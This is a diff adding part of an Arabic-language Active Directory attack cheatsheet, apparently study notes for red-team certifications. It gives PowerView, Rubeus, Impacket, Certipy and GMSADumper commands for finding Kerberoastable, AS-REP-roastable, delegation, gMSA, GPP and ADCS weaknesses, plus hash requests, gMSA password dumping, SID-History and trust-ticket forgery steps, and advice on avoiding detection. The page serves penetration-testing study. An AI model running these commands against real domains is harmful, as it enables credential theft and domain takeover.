+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>Password Spraying</strong></td>
+<td>سياسة الـ lockout + قائمة يوزرات</td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span>/<span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>⬆️ قسم Domain Policy فوق</td>
+</tr>
+<tr>
+<td><strong>Local Admin / Lateral Hunting</strong></td>
+<td>Sessions + <code>Find-*LocalAdminAccess</code></td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>⬆️ قسم 🎯 Hunting فوق</td>
+</tr>
+<tr>
+<td><strong>Child ‏→‏ Parent (SID History)</strong></td>
+<td>Parent-Child trust + SID Filtering مطفي (IntraForest) + DA في الـ child</td>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>تزوير Inter-Realm Ticket (Trust Key)</strong></td>
+<td>مفتاح حساب الـ Trust (DCSync عليه)</td>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>SID Filtering Bypass</strong> (External/Forest Trust)</td>
+<td><code>SIDFilteringForestAware</code> / <code>FilteringQuarantined</code> مطفي</td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>⬆️ قسم Trusts فوق + نوت Trusts §3.2</td>
+</tr>
+<tr>
+<td><strong>RBCD عبر الـ Trust</strong></td>
+<td>GenericWrite في الفورست التانية (بالـ SID مش الاسم)</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>⬆️ قسم RBCD فوق + نوت Trusts §4</td>
+</tr>
+<tr>
+<td><strong>FSPs / Foreign Group Membership</strong></td>
+<td><code>CN=ForeignSecurityPrincipals</code> فيه SIDs من فورست تاني جوه جروب مميز</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>PAM Trust / Shadow Principals</strong></td>
+<td><code>trustAttributes</code> فيه <code>PIM_TRUST</code> + أعضاء Shadow Principal</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>عكس اتجاه الـ Trust</strong> (بحساب الـ Trust)</td>
+<td>حساب الـ Trust نفسه عنده كلمة سر وبياخد TGT زي أي يوزر</td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>⬆️ نوت Trusts §7</td>
+</tr>
+<tr>
+<td><strong>Trust Transitivity Chaining</strong></td>
+<td>خريطة <strong>كل</strong> الـ trusts (مش بس المباشرة)</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>DCShadow</strong></td>
+<td>نفس صلاحيات DCSync + على الـ Configuration partition</td>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>Zerologon</strong> (CVE-2020-1472)</td>
+<td>Patch level بس (مش LDAP)</td>
+<td><span class="sig high" role="img" aria-label="صاخب"></span> جدًا</td>
+<td>تحت ⬇️</td>
+</tr>
+</tbody></table></div>
+<h4 id="AD-Enumeration-Cheatsheet-s90">لاقي حسابات الـ Kerberoasting <a class="anchor" href="#AD-Enumeration-Cheatsheet-s90" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -SPN | select samaccountname,serviceprincipalname,pwdlastset,admincount
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter {ServicePrincipalName -ne &quot;$null&quot;} -Properties ServicePrincipalName,PasswordLastSet,admincount |
+  select samaccountname,ServicePrincipalName,PasswordLastSet,admincount
+
+<span class="c"># <bdi dir="rtl">LDAP filter خام (أي أداة بتفهم LDAP)</bdi></span>
+(&amp;(objectCategory=user)(servicePrincipalName=*))
+
+<span class="c"># <bdi dir="rtl">Rubeus — إحصائيات + طلب تذاكر الحسابات المميزة بس</bdi></span>
+.\Rubeus.exe kerberoast /stats
+.\Rubeus.exe kerberoast /ldapfilter:'admincount=1' /nowrap
+
+<span class="c"># <bdi dir="rtl">من لينوكس</bdi></span>
+GetUserSPNs.py domain.local/user:'&lt;password&gt;' -dc-ip &lt;DC-IP&gt; -request</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> رتّب النتايج بـ <code>admincount=1</code> (يوزرز مميزين) و<code>pwdlastset</code> قديم (باسورد قديم = احتمال أضعف)‏،‏ وابعد عن الـ <strong>krbtgt</strong> وأي computer account (الـ SPNs بتاعتها مالهاش لازمة غالبًا‏،‏ هاش طويل عشوائي صعب يتفرقع)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> طلب TGS لأكتر من SPN مرة واحدة بيعمل سبايك في Event <strong>4769</strong> (خصوصًا بتشفير RC4) — استخدم <code>/ldapfilter</code> عشان تستهدف بس مش تضرب كل الـ SPNs مرة واحدة‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال (فرقعة الهاش)‏:‏</strong> نوت <a href="AD-Privilege-Escalation.html">AD-Privilege-Escalation</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s91">لاقي حسابات الـ ASREPRoasting <a class="anchor" href="#AD-Enumeration-Cheatsheet-s91" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -PreauthNotRequired | select samaccountname
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true} -Properties DoesNotRequirePreAuth | select samaccountname
+
+<span class="c"># <bdi dir="rtl">LDAP filter خام</bdi></span>
+(&amp;(objectCategory=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))
+
+<span class="c"># <bdi dir="ltr">Rubeus</bdi></span>
+.\Rubeus.exe asreproast /nowrap
+
+<span class="c"># <bdi dir="rtl">من لينوكس — من غير أي credentials لو معاك قائمة يوزرنيمز بس</bdi></span>
+GetNPUsers.py domain.local/ -usersfile users.txt -no-pass -dc-ip &lt;DC-IP&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> اليوزر لازم يكون عليه flag <strong>&quot;Do not require Kerberos preauthentication&quot;</strong>‏.‏ ميزة الهجوم ده إنك تقدر تجرّبه <strong>من غير أي credentials خالص</strong> لو معاك قائمة يوزرنيمز بس (<code>-usersfile</code> + <code>-no-pass</code>)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span>/<span class="sig med" role="img" aria-label="متوسط"></span> أهدى من Kerberoasting شوية‏،‏ لكن لسه بيعمل Event <strong>4768</strong> (AS-REQ) وممكن يتلاحظ لو اتعمل على دفعة كبيرة من اليوزرات مرة واحدة‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال‏:‏</strong> نوت <a href="AD-Privilege-Escalation.html">AD-Privilege-Escalation</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s92">لاقي أجهزة الـ Unconstrained Delegation <a class="anchor" href="#AD-Enumeration-Cheatsheet-s92" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainComputer -Unconstrained | select dnshostname
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $true} -Properties TrustedForDelegation | select dnshostname
+
+<span class="c"># <bdi dir="rtl">LDAP filter خام</bdi></span>
+(userAccountControl:1.2.840.113556.1.4.803:=524288)</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أي Computer عليه الـ flag ده (<strong>ما عدا الـ DCs نفسها</strong>‏،‏ اللي دايمًا Unconstrained افتراضيًا وده طبيعي) هدف ممتاز‏:‏ لو حصله logon من Domain Admin‏،‏ أو خليته يعمل auth ليك بإجبار (<strong>PrinterBug / PetitPotam</strong> coercion)‏،‏ هتلاقي TGT كامل متخزن في ذاكرته‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> الاستعلام نفسه هادي جدًا‏،‏ لكن الـ coercion اللي بعده <span class="sig high" role="img" aria-label="صاخب"></span> وملحوظ‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال‏:‏</strong> نوت <a href="AD-Kerberos-Delegation.html">AD-Kerberos-Delegation</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s93">لاقي الـ Constrained Delegation <a class="anchor" href="#AD-Enumeration-Cheatsheet-s93" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -TrustedToAuth
+Get-DomainComputer -TrustedToAuth
+<span class="c"># <bdi dir="rtl">أو عام (من غير فرق user/computer)</bdi></span>
+Get-DomainObject -LDAPFilter '(msDS-AllowedToDelegateTo=*)' | select samaccountname,msDS-AllowedToDelegateTo,useraccountcontrol
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -Filter {msDS-AllowedToDelegateTo -ne &quot;$null&quot;} -Properties msDS-AllowedToDelegateTo,useraccountcontrol</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> لو الـ attribute اتعبّى‏،‏ شوف بت <strong><code>TRUSTED_TO_AUTH_FOR_DELEGATION</code></strong> (<code>0x1000000</code>/16777216) في الـ <code>userAccountControl</code>‏:‏ موجود ‏←‏ <strong>Protocol Transition</strong> مفعّل (تقدر تعمل S4U2Self من غير ما تحتاج تيكت حقيقي لليوزر الهدف)‏.‏ مش موجود ‏←‏ محتاج تيكت المستخدم الأصلي الأول قبل S4U2Proxy‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> الإنومريشن هادي‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال‏:‏</strong> نوت <a href="AD-Kerberos-Delegation.html">AD-Kerberos-Delegation</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s94">تجهيز هجوم RBCD <a class="anchor" href="#AD-Enumeration-Cheatsheet-s94" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">هل أنا/جروبي عندي GenericWrite أو GenericAll على أي Computer؟</bdi></span>
+Get-DomainComputer | Get-DomainObjectAcl -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'GenericWrite|GenericAll|WriteProperty' }
+
+<span class="c"># <bdi dir="rtl">لو هتعمل حساب جهاز وهمي: اتأكد إن MachineAccountQuota مش صفر</bdi></span>
+<span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObject -Identity (Get-NetDomain) -Properties ms-DS-MachineAccountQuota
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> RBCD نادرًا ما تلاقيه <strong>جاهز</strong> (<code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> متعبّى مسبقًا) — إنت بتدوّر على <strong>إمكانية إنك تعمله بنفسك</strong>‏:‏ صلاحية GenericWrite/GenericAll على جهاز هدف + حساب (موجود‏،‏ أو computer account جديد تعمله بنفسك لو <code>MachineAccountQuota &gt; 0</code>‏،‏ الافتراضي 10) تتحكم فيه‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> الفحص هادي‏،‏ كتابة الـ attribute نفسها <span class="sig med" role="img" aria-label="متوسط"></span> (Event <strong>4742</strong>)‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال‏:‏</strong> نوت <a href="AD-Kerberos-Delegation.html">AD-Kerberos-Delegation</a> و<a href="AD-Lateral-Movement.html">AD-Lateral-Movement</a> (RBCD عبر trust)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s95">لاقي فرص الـ Shadow Credentials <a class="anchor" href="#AD-Enumeration-Cheatsheet-s95" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">فوق في قسم ACLs: أي GenericWrite/GenericAll على user أو computer كفاية</bdi></span>
+<span class="c"># <bdi dir="rtl">هل حد زرع مفتاح already؟</bdi></span>
+Get-DomainUser -Properties msDS-KeyCredentialLink | ? { $_.'msDS-KeyCredentialLink' } | select samaccountname
+
+<span class="c"># <bdi dir="rtl">Whisker — سرد/إضافة المفاتيح</bdi></span>
+.\Whisker.exe list /target:&lt;user_or_computer&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أي GenericWrite/GenericAll على يوزر أو جهاز = تقدر تزرع له &quot;مفتاح&quot; (<code>msDS-KeyCredentialLink</code>) وتاخد TGT بـ PKINIT <strong>من غير ما تعرف أو تغيّر الباسورد</strong> (أهدى بكتير من Reset Password)‏.‏ محتاج الدومين يكون <strong>Functional Level 2016+</strong> أو عنده أي <strong>Enterprise CA</strong> شغالة (PKINIT محتاج شهادة)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> كتابة الـ attribute بتعمل Event <strong>5136</strong>‏،‏ وMDI بيراقب طلبات PKINIT غير العادية‏.‏</p>
+<p class="k k-ref"><strong>التفاصيل‏:‏</strong> <a href="AD-Domain-Persistence.html">AD-Domain-Persistence</a> و<a href="AD-Privilege-Escalation.html">AD-Privilege-Escalation</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s96">لاقي الـ gMSA ومين يقدر يقرا باسوردها <a class="anchor" href="#AD-Enumeration-Cheatsheet-s96" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">PowerView — كل الـ gMSA في الدومين</bdi></span>
+Get-DomainObject -LDAPFilter '(objectClass=msDS-GroupManagedServiceAccount)' -Properties samaccountname,distinguishedname,msds-groupmsamembership
+
+<span class="c"># <bdi dir="rtl">AD Module — مين مسموح له يسحب الباسورد (PrincipalsAllowedToRetrieveManagedPassword)</bdi></span>
+Get-ADServiceAccount -Filter * -Properties PrincipalsAllowedToRetrieveManagedPassword |
+  select Name,PrincipalsAllowedToRetrieveManagedPassword
+
+<span class="c"># <bdi dir="rtl">سحب الباسورد فعليًا (لو إنت/جهازك ضمن المسموح لهم)</bdi></span>
+<span class="c"># <bdi dir="rtl">من لينوكس</bdi></span>
+GMSADumper.py -u user -p '&lt;password&gt;' -d domain.local -l &lt;DC-IP&gt;
+
+<span class="c"># <bdi dir="ltr">PowerShell — DSInternals</bdi></span>
+Get-ADServiceAccount gmsa01 -Properties 'msDS-ManagedPassword' |
+  Get-ADMSAPassword | ConvertTo-NTHash</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ gMSA عبارة عن حساب سيرفس باسورده <strong>بيتغيّر تلقائي كل 30 يوم</strong> وبتتخزّن السماحية &quot;مين يقدر يقراه&quot; في <code>PrincipalsAllowedToRetrieveManagedPassword</code> — عادةً جروب أو computer account معيّن (مثلاً السيرفرات اللي شغالة عليها السيرفس)‏.‏ لو حصلت على <strong>أي حساب من المسموح لهم</strong> (يوزر في الجروب‏،‏ أو Local System على أي جهاز من الـ list)‏،‏ تقدر تسحب باسورد الـ gMSA نفسك وتستخدمه بدل ما تحتاج NTDS.dit‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> قراءة الـ attribute LDAP عادية‏.‏ سحب الباسورد كمبدأ مسموح به هادي كمان (عملية طبيعية للحسابات المصرّح لها)‏،‏ لكن سحبها من مكان/يوزر غير معتاد ممكن يلفت نظر أي behavior analytics‏.‏</p>
+<p class="k k-ref">ما فيش نوت استغلال منفصلة — لو سحبت الباسورد استخدمه زي أي NTLM hash عادي (Pass-the-Hash‏،‏ أو Kerberos مباشرةً)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s97">وراثة صلاحيات حساب تاني بالكامل (dMSA / BadSuccessor) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s97" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">هل عندي CreateChild لـ dMSA على أي OU في الدومين؟ (ده السؤال المهم)</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs |
+  ? { $_.ObjectAceType -eq 'msDS-DelegatedManagedServiceAccount' -and $_.ActiveDirectoryRights -match 'CreateChild' } |
+  select ObjectDN,@{N='Identity';E={ConvertFrom-SID $_.SecurityIdentifier}},ActiveDirectoryRights
+
+<span class="c"># <bdi dir="rtl">أي dMSA متعمولة بالفعل في الدومين، وهي بتوّرث صلاحيات مين</bdi></span>
+Get-ADServiceAccount -Filter {ObjectClass -eq 'msDS-DelegatedManagedServiceAccount'} -Properties msDS-ManagedAccountPrecededByLink,msDS-DelegatedMSAState |
+  select Name,msDS-ManagedAccountPrecededByLink,msDS-DelegatedMSAState
+
+<span class="c"># <bdi dir="rtl">لازم فيه على الأقل DC واحد ويندوز سيرفر 2025 (schema بتاع dMSA) عشان النوع ده يكون موجود أصلًا</bdi></span>
+Get-ADDomainController -Filter * | select Name,OperatingSystem</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> dMSA نوع حسابات جديد (Windows Server 2025) معمول عشان &quot;يورث&quot; صلاحيات حساب قديم وقت الـ migration‏،‏ عن طريق ربطه بالحساب القديم في <code>msDS-ManagedAccountPrecededByLink</code> مع <code>msDS-DelegatedMSAState</code> في حالة &quot;اترحّل&quot;‏.‏ ثغرة <strong>BadSuccessor</strong> (اكتشفتها Akamai – Yuval Gordon‏،‏ مايو 2025)‏:‏ أي حد عنده صلاحية <code>CreateChild</code> لنوع الـ object ده على <strong>أي OU في الدومين كله</strong> (حتى OU فاضية مالوش لازمة تبان خطيرة) يقدر يعمل dMSA جديدة ويربطها بـ <strong>أي يوزر موجود يختاره هو</strong> (زي Domain Admin) من غير ما يعمل migration حقيقي — والـ KDC بيصدّق الربط ده ويدّي الـ dMSA (اللي الـ attacker بيتحكم فيها لإنه هو اللي عملها) كل صلاحيات وعضويات جروبات الحساب الأصلي‏.‏ يعني صلاحية &quot;إنشاء object&quot; العادية اللي كتير Admins بيدّوها من غير تفكير = طريق مباشر لـ Domain Admin‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> إنشاء الـ object وتعديل الـ links بيعمل Events <strong>5137/5136</strong> — التقنية حديثة نسبيًا (نُشرت 2025) فأدوات الكشف لسه بتتحدّث‏،‏ فمتعتمدش إنها &quot;هتعدي من غير أي أثر&quot;‏.‏</p>
+<p class="k k-ref">ما فيش نوت استغلال منفصلة لسه — المتطلب الأساسي هو إيجاد الـ CreateChild delegation ده (غالبًا من تفويض OU قديم نسيه حد)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s98">باسوردات GPP القديمة (cpassword) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s98" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">يدوي: دور في SYSVOL على ملفات XML فيها cpassword</bdi></span>
+Get-ChildItem &quot;\\&lt;domain&gt;\SYSVOL\&lt;domain&gt;\Policies&quot; -Recurse -Include *.xml -ErrorAction SilentlyContinue |
+  Select-String &quot;cpassword&quot; | select Path,LineNumber
+
+<span class="c"># <bdi dir="ltr">PowerSploit</bdi></span>
+Get-GPPPassword
+Get-GPPAutologon</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> قديمًا GPO كانت بتخزن باسوردات (Local Admin‏،‏ Scheduled Tasks‏،‏ Drive Mappings‏،‏ Autologon) مشفّرة بمفتاح <strong>AES ثابت نشرته Microsoft نفسها</strong> — أي Domain User عنده قراءة على SYSVOL (كل اليوزرز افتراضيًا) يقدر يفك تشفيرها فورًا‏.‏ باتش 2014 بيمنع <strong>الإنشاء الجديد</strong> بس مش بيمسح الملفات القديمة‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> قراءة SYSVOL عادية جدًا‏،‏ كل يوزر بيعملها يوميًا‏.‏</p>
+<p class="k k-ref">لو لقيت <code>cpassword</code>‏،‏ فكّه بـ <code>gpp-decrypt &lt;string&gt;</code> (Linux) أو المفتاح المنشور مباشرةً — مفيش نوت مخصصة ليها لإنها خطوة واحدة بس‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s99">فحص الـ AdminSDHolder (Backdoor محتمل) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s99" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -SearchBase &quot;CN=AdminSDHolder,CN=System,DC=moneycorp,DC=local&quot; -ResolveGUIDs
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\CN=AdminSDHolder,CN=System,$((Get-ADDomain).DistinguishedName)&quot;).Access</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ Object ده بيحدد صلاحيات الجروبات المحمية (Domain/Enterprise Admins..) وبينتشر عليهم تلقائيًا كل ساعة (SDProp)‏.‏ لو لقيت ACE غريبة هنا (يوزر عادي عنده GenericAll مثلاً) يبقى دي <strong>persistence backdoor</strong> مزروعة من قبلك أو من حد تاني‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> القراءة هادية‏،‏ الكتابة عليه <span class="sig high" role="img" aria-label="صاخب"></span> وملحوظة جدًا لأي دفاع بيراقب‏.‏</p>
+<p class="k k-ref"><strong>استخدامها كـ Persistence‏:‏</strong> نوت <a href="AD-Domain-Persistence.html">AD-Domain-Persistence</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s100">إنومريشن ثغرات الـ ADCS (ESC1 وأخواتها) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s100" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">Certify (ويندوز)</bdi></span>
+.\Certify.exe find /vulnerable
+
+<span class="c"># <bdi dir="rtl">Certipy (لينوكس) — بيصنّف ESC1-ESC16 تلقائي</bdi></span>
+certipy find -u user@domain.local -p '&lt;password&gt;' -dc-ip &lt;DC-IP&gt; -vulnerable -stdout</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> دوّر على CA Templates فيها <strong><code>ENROLLEE_SUPPLIES_SUBJECT</code></strong> + Enroll rights ليوزرز عاديين (ESC1)‏،‏ أو manager approval مطفي مع EKU خطير‏،‏ أو صلاحيات خطيرة على الـ CA نفسه‏.‏ القسم ده إنومريشن بس — الشرح الكامل لكل ESC وطريقة الاستغلال هيبقى في <strong>نوت ADCS مخصصة لاحقًا</strong> (لسه مش دلوقتي)‏،‏ بس كده تبقى عارف سطح الهجوم موجود ولا لأ‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> <code>certipy find</code> من غير <code>-vulnerable</code> بيعمل LDAP + RPC calls كتير على الـ CA‏.‏</p>
+<p class="k k-ref"><strong>مثال عابر للـ Forest موجود فعلًا‏:‏</strong> قسم 3.3 في نوت <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s101">الترقية من الـ Child لـ الـ Parent (SID History) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s101" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) هل أنا في Child domain وفيه trust لـ Parent/Root؟</bdi></span>
+Get-DomainTrust | ?{$_.TrustType -match 'ParentChild|TreeRoot' -and $_.TrustDirection -eq 'Bidirectional'}
+
+<span class="c"># <bdi dir="rtl">2) تأكيد مهم: الـ trust ده IntraForest <i>←</i> SID Filtering مش شغال عليه افتراضيًا</bdi></span>
+Get-ADTrust -Filter 'IntraForest -eq $true'
+
+<span class="c"># <bdi dir="rtl">3) الـ SIDs اللي هتحتاجهم: SID الدومين بتاعي + SID جروب Enterprise Admins في الـ Root</bdi></span>
+Get-DomainSID                                  <span class="c"> # <bdi dir="rtl">SID الـ Child</bdi></span>
+Get-DomainSID -Domain &lt;root-domain&gt;            <span class="c"> # <bdi dir="rtl">SID الـ Root (لعمل RID 519 بتاعه)</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الهجوم ده بيحصل بس لو إنت فعلًا <strong>Domain Admin جوه الـ child domain</strong> (precondition أساسي)‏.‏ بما إن كل الـ trusts جوه نفس الـ <strong>Forest</strong> (Parent-Child و Tree-Root) <strong>ما بيتعملهاش SID Filtering</strong>‏،‏ أي تذكرة فيها SID History بتاع <strong>Enterprise Admins</strong> (RID <code>519</code> في الـ Root) هتتقبل في أي دومين تاني بالـ Forest‏.‏ طريقتين‏:‏ (أ) لو معاك <code>krbtgt</code> بتاع الـ child ‏←‏ Golden/Diamond Ticket بـ ExtraSids = RID 519 الروت‏.‏ (ب) لو معاك بس مفتاح حساب الـ Trust ‏←‏ تزوير inter-realm ticket (تفصيل في القسم الجاي)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> استخدام تذكرة فيها SID History لجروب الـ Forest Root من دومين تاني بيعمل Event <strong>4769</strong> غريب + alert شبه مؤكد من أي أداة كشف محترمة (ده أشهر trust attack في CRTP/CRTE‏،‏ ومعظم البيئات بقت بتراقبه)‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال الكامل خطوة بخطوة‏:‏</strong> قسم 2 (2.1 Trust Key‏،‏ 2.2 krbtgt‏،‏ 2.3 Unconstrained Delegation) في نوت <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s102">تزوير Inter-Realm Ticket (مفتاح حساب الـ Trust) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s102" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">حساب الـ Trust نفسه Object عادي جوه AD — اسمه بيبان بعلامة $ في الآخر زي computer account</bdi></span>
+Get-DomainObject -LDAPFilter '(&amp;(objectClass=user)(cn=*$))' -Properties samaccountname,useraccountcontrol | ?{$_.useraccountcontrol -band 0x800} <span class="c"> # <bdi dir="ltr">INTERDOMAIN_TRUST_ACCOUNT</bdi></span>
+
+<span class="c"># <bdi dir="rtl">أو أبسط: اسم حساب الـ trust = اسم الدومين التاني نفسه</bdi></span>
+Get-DomainUser -Identity &quot;&lt;OTHER-DOMAIN&gt;$&quot;
+
+<span class="c"># <bdi dir="rtl">لو معاك DA (أو DCSync rights) في أي طرف من الاتنين <i>←</i> اسحب مفتاح الحساب ده</bdi></span>
+<span class="c"># <bdi dir="rtl">(نفس أمر DCSync العادي فوق، بس مستهدف بيه samaccountname الحساب ده بالتحديد)</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل trust (جوه الفورست أو عبر فورست) ليه <strong>حساب خاص بيه</strong> (<code>INTERDOMAIN_TRUST_ACCOUNT</code>) بمفتاح (NTLM/AES) بيتخزن في الطرفين — ده اللي بيبني عليه الـ <strong>inter-realm TGT</strong> وقت أي referral عادي‏.‏ لو سحبت المفتاح ده (DCSync على حساب الـ trust‏،‏ مش على كل الدومين)‏،‏ تقدر تزوّر inter-realm TGT بنفسك (تذكرة referral مزوّرة) وتتخطى الـ Kerberos الطبيعي تمامًا — بديل لـ Golden Ticket لما مالكش <code>krbtgt</code> بس عندك وصول لحساب الـ trust‏.‏ الطريقة دي بتشتغل سواء الـ trust جوه الفورست (قسم اللي فات) أو trust خارجي‏.‏</p>
